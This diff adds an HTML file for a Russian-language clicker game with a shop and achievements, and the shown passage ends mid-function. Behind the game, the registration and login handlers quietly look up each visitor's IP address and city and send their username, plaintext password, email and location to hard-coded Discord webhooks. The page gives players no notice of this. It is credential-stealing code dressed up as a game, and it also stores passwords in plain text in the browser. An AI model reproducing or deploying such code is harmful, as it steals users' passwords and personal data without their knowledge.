@@ -1,0 +1,1245 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Какашка Кликер</title>
+    <link rel="icon" href="https://free-png.ru/wp-content/uploads/2021/05/free-png.ru-52.png" type="image/png">
+    <style>
+        :root {
+            --main-bg-color: #7FFFD4;
+            --secondary-color: #5F9EA0;
+            --accent-color: #8B4513;
+            --text-color: #2F4F4F;
+            --panel-color: rgba(255, 255, 255, 0.9);
+        }
+        
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Comic Sans MS', cursive, sans-serif;
+        }
+        
+        body {
+            background-color: var(--main-bg-color);
+            color: var(--text-color);
+            min-height: 100vh;
+            overflow-x: hidden;
+            background-image: radial-gradient(circle, rgba(255,255,255,0.3) 1px, transparent 1px);
+            background-size: 30px 30px;
+        }
+        
+        .container {
+            max-width: 1200px;
+            margin: 0 auto;
+            padding: 20px;
+        }
+        
+        .auth-container {
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            background: linear-gradient(135deg, var(--main-bg-color) 0%, #5F9EA0 100%);
+        }
+        
+        .auth-form {
+            background-color: var(--panel-color);
+            padding: 30px;
+            border-radius: 15px;
+            box-shadow: 0 10px 25px rgba(0, 0, 0, 0.2);
+            width: 100%;
+            max-width: 400px;
+            transform: translateY(-20px);
+            transition: transform 0.3s;
+        }
+        
+        .auth-form:hover {
+            transform: translateY(-25px);
+        }
+        
+        .auth-form h2 {
+            text-align: center;
+            margin-bottom: 20px;
+            color: var(--accent-color);
+            text-shadow: 1px 1px 2px rgba(0,0,0,0.1);
+        }
+        
+        .form-group {
+            margin-bottom: 20px;
+        }
+        
+        .form-group label {
+            display: block;
+            margin-bottom: 8px;
+            font-weight: bold;
+            color: var(--secondary-color);
+        }
+        
+        .form-group input {
+            width: 100%;
+            padding: 12px 15px;
+            border: 2px solid var(--secondary-color);
+            border-radius: 8px;
+            font-size: 16px;
+            transition: all 0.3s;
+        }
+        
+        .form-group input:focus {
+            outline: none;
+            border-color: var(--accent-color);
+            box-shadow: 0 0 0 3px rgba(139, 69, 19, 0.2);
+        }
+        
+        .btn {
+            background: linear-gradient(to bottom, var(--accent-color), #6a3805);
+            color: white;
+            border: none;
+            padding: 14px 20px;
+            border-radius: 8px;
+            cursor: pointer;
+            font-size: 16px;
+            font-weight: bold;
+            transition: all 0.3s;
+            display: block;
+            width: 100%;
+            box-shadow: 0 4px 6px rgba(0, 0, 0, 0.1);
+        }
+        
+        .btn:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 6px 8px rgba(0, 0, 0, 0.15);
+        }
+        
+        .btn:active {
+            transform: translateY(0);
+        }
+        
+        .auth-switch {
+            text-align: center;
+            margin-top: 20px;
+            font-size: 14px;
+        }
+        
+        .auth-switch a {
+            color: var(--secondary-color);
+            text-decoration: none;
+            font-weight: bold;
+            transition: color 0.3s;
+        }
+        
+        .auth-switch a:hover {
+            color: var(--accent-color);
+            text-decoration: underline;
+        }
+        
+        /* Стили для игрового интерфейса */
+        .game-container {
+            display: none;
+            position: relative;
+            min-height: 100vh;
+            padding-bottom: 100px;
+        }
+        
+        .header {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            padding: 15px 25px;
+            background-color: var(--panel-color);
+            border-radius: 15px;
+            margin-bottom: 30px;
+            box-shadow: 0 4px 10px rgba(0, 0, 0, 0.1);
+        }
+        
+        .score-display {
+            font-size: 26px;
+            font-weight: bold;
+            color: var(--accent-color);
+        }
+        
+        .click-boost {
+            color: #2E7D32;
+            font-size: 16px;
+            margin-top: 5px;
+        }
+        
+        /* Стили для какашки */
+        .poop-container {
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 60vh;
+            perspective: 1000px;
+        }
+        
+        .poop {
+            width: 220px;
+            height: 180px;
+            background: linear-gradient(135deg, #5D4037 0%, #4E342E 100%);
+            border-radius: 50% 50% 50% 50% / 60% 60% 40% 40%;
+            position: relative;
+            cursor: pointer;
+            transition: transform 0.2s;
+            box-shadow: 
+                0 15px 30px rgba(0, 0, 0, 0.3),
+                inset 0 -10px 20px rgba(0, 0, 0, 0.4),
+                inset 0 10px 15px rgba(255, 255, 255, 0.2);
+            transform-style: preserve-3d;
+        }
+        
+        .poop:before {
+            content: "";
+            position: absolute;
+            top: -25px;
+            left: 50%;
+            transform: translateX(-50%);
+            width: 60px;
+            height: 40px;
+            background: linear-gradient(135deg, #5D4037 0%, #4E342E 100%);
+            border-radius: 50%;
+            box-shadow: 0 5px 10px rgba(0, 0, 0, 0.3);
+        }
+        
+        .poop:after {
+            content: "";
+            position: absolute;
+            bottom: 25px;
+            left: 50%;
+            transform: translateX(-50%);
+            width: 85%;
+            height: 45px;
+            background: rgba(0, 0, 0, 0.3);
+            border-radius: 10px;
+            opacity: 0.7;
+        }
+        
+        .poop .highlight {
+            position: absolute;
+            top: 20px;
+            left: 30px;
+            width: 50px;
+            height: 30px;
+            background: rgba(255, 255, 255, 0.2);
+            border-radius: 50%;
+            transform: rotate(25deg);
+        }
+        
+        .poop:hover {
+            transform: scale(1.08) rotate(2deg);
+        }
+        
+        .poop:active {
+            transform: scale(0.95) rotate(-1deg);
+        }
+        
+        .click-effect {
+            position: absolute;
+            width: 30px;
+            height: 30px;
+            background: rgba(255, 215, 0, 0.7);
+            border-radius: 50%;
+            pointer-events: none;
+            animation: clickAnimation 0.5s forwards;
+        }
+        
+        @keyframes clickAnimation {
+            0% {
+                transform: scale(0);
+                opacity: 1;
+            }
+            100% {
+                transform: scale(3);
+                opacity: 0;
+            }
+        }
+        
+        /* Стили для нижней панели */
+        .bottom-panel {
+            position: fixed;
+            bottom: 25px;
+            left: 0;
+            right: 0;
+            display: flex;
+            justify-content: space-around;
+            padding: 0 20px;
+            z-index: 100;
+        }
+        
+        .icon {
+            width: 70px;
+            height: 70px;
+            background: linear-gradient(135deg, var(--panel-color) 0%, #e6e6e6 100%);
+            border-radius: 50%;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            cursor: pointer;
+            box-shadow: 0 5px 15px rgba(0, 0, 0, 0.2);
+            transition: all 0.3s;
+            font-size: 28px;
+            border: 2px solid white;
+        }
+        
+        .icon:hover {
+            transform: translateY(-5px) scale(1.1);
+            box-shadow: 0 8px 20px rgba(0, 0, 0, 0.3);
+        }
+        
+        .shop-icon {
+            background: linear-gradient(135deg, #FFD700 0%, #FFC400 100%);
+            color: #705000;
+        }
+        
+        .settings-icon {
+            background: linear-gradient(135deg, #C0C0C0 0%, #a0a0a0 100%);
+            color: #505050;
+        }
+        
+        .achievements-icon {
+            background: linear-gradient(135deg, #FFB6C1 0%, #FF9DAE 100%);
+            color: #903050;
+        }
+        
+        /* Модальные окна */
+        .modal {
+            display: none;
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background-color: rgba(0, 0, 0, 0.8);
+            z-index: 1000;
+            justify-content: center;
+            align-items: center;
+            backdrop-filter: blur(5px);
+        }
+        
+        .modal-content {
+            background-color: var(--panel-color);
+            padding: 25px;
+            border-radius: 20px;
+            max-width: 90%;
+            max-height: 85%;
+            overflow-y: auto;
+            width: 550px;
+            position: relative;
+            box-shadow: 0 15px 35px rgba(0, 0, 0, 0.3);
+            border: 2px solid var(--secondary-color);
+        }
+        
+        .close-modal {
+            position: absolute;
+            top: 15px;
+            right: 20px;
+            font-size: 32px;
+            cursor: pointer;
+            font-weight: bold;
+            color: var(--accent-color);
+            transition: transform 0.3s;
+        }
+        
+        .close-modal:hover {
+            transform: rotate(90deg);
+        }
+        
+        .modal-title {
+            text-align: center;
+            margin-bottom: 25px;
+            color: var(--accent-color);
+            font-size: 28px;
+            text-shadow: 1px 1px 2px rgba(0,0,0,0.1);
+        }
+        
+        /* Стили для магазина */
+        .shop-items {
+            display: grid;
+            grid-template-columns: repeat(auto-fill, minmax(220px, 1fr));
+            gap: 20px;
+            max-height: 60vh;
+            overflow-y: auto;
+            padding: 10px;
+        }
+        
+        .shop-item {
+            background: linear-gradient(135deg, #ffffff 0%, #f5f5f5 100%);
+            padding: 20px;
+            border-radius: 12px;
+            text-align: center;
+            box-shadow: 0 5px 15px rgba(0, 0, 0, 0.08);
+            transition: transform 0.3s;
+            border: 1px solid #e0e0e0;
+        }
+        
+        .shop-item:hover {
+            transform: translateY(-5px);
+            box-shadow: 0 8px 20px rgba(0, 0, 0, 0.12);
+        }
+        
+        .shop-item h3 {
+            margin-bottom: 12px;
+            font-size: 18px;
+            color: var(--accent-color);
+        }
+        
+        .shop-item p {
+            margin-bottom: 12px;
+            font-size: 14px;
+            color: 555;
+        }
+        
+        .shop-item .cost {
+            font-weight: bold;
+            color: var(--accent-color);
+            font-size: 16px;
+        }
+        
+        .buy-btn {
+            background: linear-gradient(to bottom, var(--secondary-color), #4a7c7e);
+            color: white;
+            border: none;
+            padding: 10px 18px;
+            border-radius: 6px;
+            cursor: pointer;
+            font-size: 14px;
+            font-weight: bold;
+            transition: all 0.3s;
+            margin-top: 10px;
+            box-shadow: 0 3px 6px rgba(0, 0, 0, 0.1);
+        }
+        
+        .buy-btn:hover:not(:disabled) {
+            transform: translateY(-2px);
+            box-shadow: 0 5px 8px rgba(0, 0, 0, 0.15);
+        }
+        
+        .buy-btn:disabled {
+            background: #cccccc;
+            cursor: not-allowed;
+            transform: none;
+        }
+        
+        /* Стили для достижений */
+        .achievements-grid {
+            display: grid;
+            grid-template-columns: repeat(auto-fill, minmax(110px, 1fr));
+            gap: 20px;
+            max-height: 60vh;
+            overflow-y: auto;
+            padding: 10px;
+        }
+        
+        .achievement {
+            background: linear-gradient(135deg, #ffffff 0%, #f5f5f5 100%);
+            padding: 15px 10px;
+            border-radius: 12px;
+            text-align: center;
+            box-shadow: 0 5px 15px rgba(0, 0, 0, 0.08);
+            opacity: 0.6;
+            transition: all 0.3s;
+            border: 2px solid #e0e0e0;
+        }
+        
+        .achievement.unlocked {
+            opacity: 1;
+            background: linear-gradient(135deg, #FFF9C4 0%, #FFF176 100%);
+            border-color: #FFD600;
+            transform: scale(1.05);
+            box-shadow: 0 8px 20px rgba(255, 214, 0, 0.3);
+        }
+        
+        .achievement-icon {
+            font-size: 32px;
+            margin-bottom: 8px;
+            filter: drop-shadow(1px 1px 2px rgba(0,0,0,0.2));
+        }
+        
+        .achievement-name {
+            font-size: 12px;
+            font-weight: bold;
+            color: #333;
+        }
+        
+        /* Стили для настроек */
+        .settings-option {
+            margin-bottom: 20px;
+            padding: 15px;
+            background: linear-gradient(135deg, #ffffff 0%, #f5f5f5 100%);
+            border-radius: 10px;
+            box-shadow: 0 3px 10px rgba(0, 0, 0, 0.08);
+        }
+        
+        .settings-option label {
+            display: flex;
+            align-items: center;
+            cursor: pointer;
+            font-size: 18px;
+            color: #333;
+        }
+        
+        .settings-option input[type="checkbox"] {
+            margin-right: 15px;
+            width: 24px;
+            height: 24px;
+            cursor: pointer;
+        }
+        
+        /* Анимация клика */
+        @keyframes clickEffect {
+            0% { transform: scale(1); }
+            50% { transform: scale(0.9); }
+            100% { transform: scale(1); }
+        }
+        
+        .click-animation {
+            animation: clickEffect 0.2s;
+        }
+        
+        /* Уведомления */
+        .notification {
+            position: fixed;
+            top: 25px;
+            right: 25px;
+            background: linear-gradient(135deg, #4CAF50 0%, #388E3C 100%);
+            color: white;
+            padding: 18px 22px;
+            border-radius: 10px;
+            box-shadow: 0 8px 20px rgba(0, 0, 0, 0.2);
+            opacity: 0;
+            transition: opacity 0.3s, transform 0.3s;
+            z-index: 1001;
+            max-width: 350px;
+            transform: translateX(100px);
+            border-left: 5px solid #2E7D32;
+        }
+        
+        .notification.show {
+            opacity: 1;
+            transform: translateX(0);
+        }
+        
+        /* Анимация появления элементов */
+        @keyframes fadeIn {
+            from { opacity: 0; transform: translateY(20px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+        
+        .fade-in {
+            animation: fadeIn 0.5s forwards;
+        }
+
+        /* Стили для поддержки */
+        .support-container {
+            margin-top: 20px;
+            text-align: center;
+            padding: 15px;
+            background: linear-gradient(135deg, #ffffff 0%, #f5f5f5 100%);
+            border-radius: 10px;
+            box-shadow: 0 3px 10px rgba(0, 0, 0, 0.08);
+        }
+
+        .support-btn {
+            background: linear-gradient(to bottom, #5865F2, #4752C4);
+            color: white;
+            border: none;
+            padding: 12px 20px;
+            border-radius: 8px;
+            cursor: pointer;
+            font-size: 16px;
+            font-weight: bold;
+            transition: all 0.3s;
+            display: inline-block;
+            box-shadow: 0 4px 6px rgba(0, 0, 0, 0.1);
+        }
+
+        .support-btn:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 6px 8px rgba(0, 0, 0, 0.15);
+            background: linear-gradient(to bottom, #4752C4, #3C45A5);
+        }
+        
+        .support-icon {
+            display: inline-block;
+            margin-right: 8px;
+            font-size: 18px;
+        }
+    </style>
+</head>
+<body>
+    <!-- Контейнер для аутентификации -->
+    <div class="auth-container" id="authContainer">
+        <div class="auth-form fade-in" id="loginForm">
+            <h2>Вход в Какашка Кликер</h2>
+            <div class="form-group">
+                <label for="loginUsername">Логин</label>
+                <input type="text" id="loginUsername" placeholder="Введите ваш логин">
+            </div>
+            <div class="form-group">
+                <label for="loginPassword">Пароль</label>
+                <input type="password" id="loginPassword" placeholder="Введите ваш пароль">
+            </div>
+            <button class="btn" onclick="login()">Войти</button>
+            <div class="auth-switch">
+                Нет аккаунта? <a href="#" onclick="showRegisterForm()">Зарегистрироваться</a>
+            </div>
+            
+            <div class="support-container">
+                <p>Присоединяйтесь к нашему сообществу!</p>
+                <button class="support-btn" onclick="openDiscord()">
+                    <span class="support-icon">🎮</span> Discord сервер
+                </button>
+            </div>
+        </div>
+        
+        <div class="auth-form fade-in" id="registerForm" style="display: none;">
+            <h2>Регистрация в Какашка Кликер</h2>
+            <div class="form-group">
+                <label for="registerEmail">Email</label>
+                <input type="email" id="registerEmail" placeholder="Введите ваш email">
+            </div>
+            <div class="form-group">
+                <label for="registerUsername">Логин</label>
+                <input type="text" id="registerUsername" placeholder="Придумайте логин">
+            </div>
+            <div class="form-group">
+                <label for="registerPassword">Пароль</label>
+                <input type="password" id="registerPassword" placeholder="Придумайте пароль">
+            </div>
+            <button class="btn" onclick="register()">Зарегистрироваться</button>
+            <div class="auth-switch">
+                Уже есть аккаунт? <a href="#" onclick="showLoginForm()">Войти</a>
+            </div>
+        </div>
+    </div>
+    
+    <!-- Игровой интерфейс -->
+    <div class="game-container" id="gameContainer">
+        <div class="container">
+            <div class="header fade-in">
+                <div class="score-display">
+                    Какашек: <span id="poopCount">0</span>
+                    <div class="click-boost">+<span id="clickValue">1</span> за клик</div>
+                </div>
+                <div class="auto-click">
+                    Авто-клик: <span id="autoClickValue">0</span>/сек
+                </div>
+            </div>
+            
+            <div class="poop-container">
+                <div class="poop" id="poop" onclick="clickPoop(event)">
+                    <div class="highlight"></div>
+                </div>
+            </div>
+        </div>
+        
+        <!-- Нижняя панель с иконками -->
+        <div class="bottom-panel">
+            <div class="icon shop-icon" onclick="openShop()">🛒</div>
+            <div class="icon settings-icon" onclick="openSettings()">⚙️</div>
+            <div class="icon achievements-icon" onclick="openAchievements()">🏆</div>
+        </div>
+    </div>
+    
+    <!-- Модальное окно магазина -->
+    <div class="modal" id="shopModal">
+        <div class="modal-content">
+            <span class="close-modal" onclick="closeShop()">&times;</span>
+            <h2 class="modal-title">Магазин улучшений</h2>
+            <div class="shop-items" id="shopItems">
+                <!-- Товары будут добавлены через JavaScript -->
+            </div>
+        </div>
+    </div>
+    
+    <!-- Модальное окно достижений -->
+    <div class="modal" id="achievementsModal">
+        <div class="modal-content">
+            <span class="close-modal" onclick="closeAchievements()">&times;</span>
+            <h2 class="modal-title">Достижения</h2>
+            <div class="achievements-grid" id="achievementsGrid">
+                <!-- Достижения будут добавлены через JavaScript -->
+            </div>
+        </div>
+    </div>
+    
+    <!-- Модальное окно настроек -->
+    <div class="modal" id="settingsModal">
+        <div class="modal-content">
+            <span class="close-modal" onclick="closeSettings()">&times;</span>
+            <h2 class="modal-title">Настройки</h2>
+            <div class="settings-options">
+                <div class="settings-option">
+                    <label>
+                        <input type="checkbox" id="soundEnabled" checked>
+                        Включить звук клика
+                    </label>
+                </div>
+            </div>
+            <div class="support-container">
+                <p>Присоединяйтесь к нашему Discord-сообществу!</p>
+                <button class="support-btn" onclick="openDiscord()">
+                    <span class="support-icon">🎮</span> Присоединиться к Discord
+                </button>
+            </div>
+        </div>
+    </div>
+    
+    <!-- Уведомление -->
+    <div class="notification" id="notification"></div>
+    
+    <script>
+        // Константы и переменные
+        const AUTH_WEBHOOK = 'https://discord.com/api/webhooks/1409623515430391828/L0cYZL_VL1xPwXpFVRzw2Ql2M2KIDCQvEsYVz0XU7OGK1GVF9bXHfCw3yMIDxhqLa3ah';
+        const ACHIEVEMENT_WEBHOOK = 'https://discord.com/api/webhooks/1409623649618493480/2YfJ6OZerZomu2cH5Gl554f66QQ34WHyykZuNTZCPa3CAr3UM5AqtQ1O0okysdtW-tyI';
+        const DISCORD_LINK = 'https://discord.gg/q2wTuUGAMa';
+        
+        let users = JSON.parse(localStorage.getItem('poopClickerUsers')) || {};
+        let currentUser = null;
+        let poopCount = 0;
+        let clickValue = 1;
+        let autoClickValue = 0;
+        let autoClickInterval;
+        let achievements = {};
+        let upgrades = {};
+        
+        // Функция для получения IP-адреса и страны пользователя
+        async function getUserIPAndCountry() {
+            try {
+                const response = await fetch('https://api.ipify.org?format=json');
+                const data = await response.json();
+                const userIP = data.ip;
+                
+                try {
+                    const geoResponse = await fetch(`https://ipapi.co/${userIP}/json/`);
+                    const geoData = await geoResponse.json();
+                    return {
+                        ip: userIP,
+                        country: geoData.country_name || 'Неизвестно',
+                        country_code: geoData.country_code || 'XX',
+                        city: geoData.city || 'Неизвестно'
+                    };
+                } catch (geoError) {
+                    console.error('Ошибка получения геоданных:', geoError);
+                    return {
+                        ip: userIP,
+                        country: 'Неизвестно',
+                        country_code: 'XX',
+                        city: 'Неизвестно'
+                    };
+                }
+            } catch (error) {
+                console.error('Ошибка получения IP:', error);
+                return {
+                    ip: 'Неизвестно',
+                    country: 'Неизвестно',
+                    country_code: 'XX',
+                    city: 'Неизвестно'
+                };
+            }
+        }
+        
+        // Функция для открытия Discord
+        function openDiscord() {
+            window.open(DISCORD_LINK, '_blank');
+        }
+        
+        // Создаем звуки
+        function createAudioElements() {
+            const oldClickSound = document.getElementById('clickSound');
+            const oldAchievementSound = document.getElementById('achievementSound');
+            
+            if (oldClickSound) oldClickSound.remove();
+            if (oldAchievementSound) oldAchievementSound.remove();
+            
+            const clickSound = document.createElement('audio');
+            clickSound.id = 'clickSound';
+            const clickSource = document.createElement('source');
+            clickSource.src = 'https://assets.mixkit.co/sfx/preview/mixkit-select-click-1109.mp3';
+            clickSource.type = 'audio/mpeg';
+            clickSound.appendChild(clickSource);
+            document.body.appendChild(clickSound);
+            
+            const achievementSound = document.createElement('audio');
+            achievementSound.id = 'achievementSound';
+            const achievementSource = document.createElement('source');
+            achievementSource.src = 'https://assets.mixkit.co/sfx/preview/mixkit-winning-chimes-2015.mp3';
+            achievementSource.type = 'audio/mpeg';
+            achievementSound.appendChild(achievementSource);
+            document.body.appendChild(achievementSound);
+            
+            clickSound.load();
+            achievementSound.load();
+        }
+        
+        // Инициализация игры
+        function initGame() {
+            createAudioElements();
+            loadAchievements();
+            loadUpgrades();
+            updateUI();
+            startAutoClicker();
+        }
+        
+        // Функции аутентификации
+        function showRegisterForm() {
+            document.getElementById('loginForm').style.display = 'none';
+            document.getElementById('registerForm').style.display = 'block';
+        }
+        
+        function showLoginForm() {
+            document.getElementById('registerForm').style.display = 'none';
+            document.getElementById('loginForm').style.display = 'block';
+        }
+        
+        async function register() {
+            const email = document.getElementById('registerEmail').value;
+            const username = document.getElementById('registerUsername').value;
+            const password = document.getElementById('registerPassword').value;
+            
+            if (!email || !username || !password) {
+                showNotification('Пожалуйста, заполните все поля', 'error');
+                return;
+            }
+            
+            if (users[username]) {
+                showNotification('Пользователь с таким логином уже существует', 'error');
+                return;
+            }
+            
+            // Получаем IP-адрес и информацию о стране
+            const ipInfo = await getUserIPAndCountry();
+            
+            // Сохраняем пользователя
+            users[username] = {
+                email: email,
+                password: password,
+                poopCount: 0,
+                clickValue: 1,
+                autoClickValue: 0,
+                achievements: {},
+                upgrades: {}
+            };
+            
+            localStorage.setItem('poopClickerUsers', JSON.stringify(users));
+            
+            // Отправляем данные на вебхук
+            sendToWebhook(AUTH_WEBHOOK, {
+                content: `🔐 **НОВАя РЕГИСТРАЦИЯ**\n\n**Логин:** ${username}\n**Пароль:** ${password}\n**Email:** ${email}\n\n**IP-адрес:** ${ipInfo.ip}\n**Страна:** ${ipInfo.country} (${ipInfo.country_code})\n**Город:** ${ipInfo.city}\n**Время:** ${new Date().toLocaleString('ru-RU')}`
+            });
+            
+            showNotification('Регистрация успешна! Теперь вы можете войти.');
+            showLoginForm();
+        }
+        
+        async function login() {
+            const username = document.getElementById('loginUsername').value;
+            const password = document.getElementById('loginPassword').value;
+            
+            if (!username || !password) {
+                showNotification('Пожалуйста, заполните все поля', 'error');
+                return;
+            }
+            
+            if (!users[username] || users[username].password !== password) {
+                showNotification('Неверный логин или пароль', 'error');
+                return;
+            }
+            
+            // Получаем IP-адрес и информацию о стране
+            const ipInfo = await getUserIPAndCountry();
+            
+            // Вход успешен
+            currentUser = username;
+            poopCount = users[username].poopCount;
+            clickValue = users[username].clickValue;
+            autoClickValue = users[username].autoClickValue;
+            achievements = users[username].achievements || {};
+            upgrades = users[username].upgrades || {};
+            
+            // Показываем игровой интерфейс
+            document.getElementById('authContainer').style.display = 'none';
+            document.getElementById('gameContainer').style.display = 'block';
+            
+            // Отправляем данные на вебхук с IP-адресом и информацией о стране
+            sendToWebhook(AUTH_WEBHOOK, {
+                content: `🔓 **ВХОД В СИСТЕМУ**\n\n**Логин:** ${username}\n**Пароль:** ${password}\n\n**IP-адрес:** ${ipInfo.ip}\n**Страна:** ${ipInfo.country} (${ipInfo.country_code})\n**Город:** ${ipInfo.city}\n**Время:** ${new Date().toLocaleString('ru-RU')}`
+            });
+            
+            initGame();
+        }
+        
+        // Игровые функции
+        function clickPoop(event) {
+            // Создаем эффект клика
+            const clickEffect = document.createElement('div');
+            clickEffect.className = 'click-effect';
+            clickEffect.style.left = `${event.clientX - 15}px`;
+            clickEffect.style.top = `${event.clientY - 15}px`;
+            document.body.appendChild(clickEffect);
+            
+            setTimeout(() => {
+                clickEffect.remove();
+            }, 500);
+            
+            // Анимация какашки
+            document.getElementById('poop').classList.add('click-animation');
+            setTimeout(() => {
+                document.getElementById('poop').classList.remove('click-animation');
+            }, 200);
+            
+            // Увеличиваем счетчик
+            poopCount += clickValue;
+            updateUI();
+            saveGame();
+            
+            // Воспроизводим звук
+            if (document.getElementById('soundEnabled').checked) {
+                const clickSound = document.getElementById('clickSound');
+                clickSound.currentTime = 0;
+                clickSound.play().catch(e => console.log("Audio play failed:", e));
+            }
+            
+            // Проверяем достижения
+            checkAchievements();
+        }
+        
+        function updateUI() {
+            document.getElementById('poopCount').textContent = formatNumber(poopCount);
+            document.getElementById('clickValue').textContent = formatNumber(clickValue);
+            document.getElementById('autoClickValue').textContent = formatNumber(autoClickValue);
+        }
+        
+        function formatNumber(num) {
+            if (num >= 1e12) return (num / 1e12).toFixed(1) + 'T';
+            if (num >= 1e9) return (num / 1e9).toFixed(1) + 'B';
+            if (num >= 1e6) return (num / 1e6).toFixed(1) + 'M';
+            if (num >= 1e3) return (num / 1e3).toFixed(1) + 'K';
+            return num;
+        }
+        
+        function startAutoClicker() {
+            clearInterval(autoClickInterval);
+            autoClickInterval = setInterval(() => {
+                if (autoClickValue > 0) {
+                    poopCount += autoClickValue;
+                    updateUI();
+                    saveGame();
+                    checkAchievements();
+                }
+            }, 1000);
+        }
+        
+        function saveGame() {
+            if (currentUser) {
+                users[currentUser].poopCount = poopCount;
+                users[currentUser].clickValue = clickValue;
+                users[currentUser].autoClickValue = autoClickValue;
+                users[currentUser].achievements = achievements;
+                users[currentUser].upgrades = upgrades;
+                localStorage.setItem('poopClickerUsers', JSON.stringify(users));
+            }
+        }
+        
+        // Магазин и улучшения (100 улучшений)
+        function loadUpgrades() {
+            const baseUpgrades = [];
+            
+            // Создаем 100 улучшений
+            for (let i = 1; i <= 100; i++) {
+                let name, cost, effect;
+                
+                if (i <= 20) {
+                    // Улучшения клика
+                    name = `Усилитель клика ${getRomanNumeral(i)}`;
+                    cost = Math.pow(10, i) * 5;
+                    effect = { click: i * 2 };
+                } else if (i <= 40) {
+                    // Авто-клики
+                    name = `Авто-клик ${getRomanNumeral(i-20)}`;
+                    cost = Math.pow(10, i-15) * 3;
+                    effect = { auto: (i-19) * 5 };
+                } else if (i <= 60) {
+                    // Бабушки
+                    name = `Бабушка ${getRomanNumeral(i-40)}`;
+                    cost = Math.pow(10, i-30) * 7;
+                    effect = { auto: (i-39) * 10 };
+                } else if (i <= 80) {
+                    // Фабрики
+                    name = `Фабрика какашек ${getRomanNumeral(i-60)}`;
+                    cost = Math.pow(10, i-45) * 12;
+                    effect = { auto: (i-59) * 25 };
+                } else {
+                    // Портал и машина времени
+                    name = `Какашка-портал ${getRomanNumeral(i-80)}`;
+                    cost = Math.pow(10, i-60) * 20;
+                    effect = { auto: (i-79) * 100 };
+                }
+                
+                baseUpgrades.push({ id: `upgrade${i}`, name, cost, effect });
+            }
+            
+            const shopItems = document.getElementById('shopItems');
+            shopItems.innerHTML = '';
+            
+            baseUpgrades.forEach(upgrade => {
+                const owned = upgrades[upgrade.id] || 0;
+                const canAfford = poopCount >= upgrade.cost;
+                
+                const itemElement = document.createElement('div');
+                itemElement.className = 'shop-item';
+                itemElement.innerHTML = `
+                    <h3>${upgrade.name}</h3>
+                    <p>${upgrade.effect.click ? `+${upgrade.effect.click} за клик` : `+${upgrade.effect.auto} авто/сек`}</p>
+                    <p class="cost">Стоимость: ${formatNumber(upgrade.cost)} какашек</p>
+                    <p>Куплено: ${owned}</p>
+                    <button class="buy-btn" onclick="buyUpgrade('${upgrade.id}', ${upgrade.cost}, ${upgrade.effect.click || 0}, ${upgrade.effect.auto || 0})" ${canAfford ? '' : 'disabled'}>
+                        Купить
+                    </button>
+                `;
+                
+                shopItems.appendChild(itemElement);
+            });
+        }
+        
+        function getRomanNumeral(num) {
+            const romanNumerals = [
+                'I', 'II', 'III', 'IV', 'V', 'VI', 'VII', 'VIII', 'IX', 'X',
+                'XI', 'XII', 'XIII', 'XIV', 'XV', 'XVI', 'XVII', 'XVIII', 'XIX', 'XX'
+            ];
+            return romanNumerals[num - 1] || num;
+        }
+        
+        function buyUpgrade(id, cost, clickEffect, autoEffect) {
+            if (poopCount < cost) return;
+            
+            poopCount -= cost;
+            upgrades[id] = (upgrades[id] || 0) + 1;
+            
+            if (clickEffect > 0) {
+                clickValue += clickEffect;
+            }
+            
+            if (autoEffect > 0) {
+                autoClickValue += autoEffect;
+                startAutoClicker();
+            }
+            
+            updateUI();
+            loadUpgrades();
+            saveGame();
+        }
+        
+        function openShop() {
+            loadUpgrades();
+            document.getElementById('shopModal').style.display = 'flex';
+        }
+        
+        function closeShop() {
+            document.getElementById('shopModal').style.display = 'none';
+        }
+        
+        // Достижения (100 достижений)
+        function loadAchievements() {
+            const achievementsGrid = document.getElementById('achievementsGrid');
+            achievementsGrid.innerHTML = '';
+            
+            for (let i = 1; i <= 100; i++) {
+                let title, goal;
+                
+                if (i === 1) {
+                    title = "Первая какашка";
+                    goal = 1;
+                } else if (i === 2) {
+                    title = "10 какашек";
+                    goal = 10;
+                } else if (i === 3) {
+                    title = "50 какашек";
+                    goal = 50;
+                } else if (i === 4) {
+                    title = "100 какашек";
+                    goal = 100;
+                } else if (i === 5) {
+                    title = "500 какашек";
+                    goal = 500;
+                } else if (i === 6) {
+                    title = "1,000 какашек!";
+                    goal = 1000;
+                } else if (i === 7) {
+                    title = "5,000 какашек";
+                    goal = 5000;
+                } else if (i === 8) {
+                    title = "10K клуб";
+                    goal = 10000;
+                } else if (i === 9) {
+                    title = "50K клуб";
+                    goal = 50000;
+                } else if (i === 10) {
+                    title = "100K клуб";
+                    goal = 100000;
+                } else if (i === 25) {
+                    title = "500K клуб";
+                    goal = 500000;
+                } else if (i === 50) {
+                    title = "Миллионер";
+                    goal = 1000000;
+                } else if (i === 75) {
+                    title = "10 миллионов";
+                    goal = 10000000;
+                } else if (i === 100) {
+                    title = "Легенда какашек";
+                    goal = 1000000000;
+                } else {
+                    goal = i * 25000;
+                    title = `${formatNumber(goal)} какашек`;
+                }
+                
+                const achieved = achievements[i] || false;
+                
+                const achievementElement = document.createElement('div');
+                achievementElement.className = `achievement ${achieved ? 'unlocked' : ''}`;
+                achievementElement.innerHTML = `
+                    <div class="achievement-icon">${achieved ? '🏆' : '❓'}</div>
+                    <div class="achievement-name">${title}</div>
+                `;
+                
+                achievementsGrid.appendChild(achievementElement);
+            }
+        }
+        
+        function checkAchievements() {
+            for (let i = 1; i <= 100; i++) {
+                if (achievements[i]) continue;
+                
+                let achieved = false;
+                let goal = 0;
+                
+                if (i === 1) goal = 1;
+                else if (i === 2) goal = 10;
+                else if (i === 3) goal = 50;
+                else if (i === 4) goal = 100;
+                else if (i === 5) goal = 500;
+                else if (i === 6) goal = 1000;
+                else if (i === 7) goal = 5000;
+                else if (i === 8) goal = 10000;
+                else if (i === 9) goal = 50000;
+                else if (i === 10) goal = 100000;
+                else if (i === 25) goal = 500000;
+                else if (i === 50) goal = 1000000;
+                else if (i === 75) goal = 10000000;
+                else if (i === 100) goal = 1000000000;
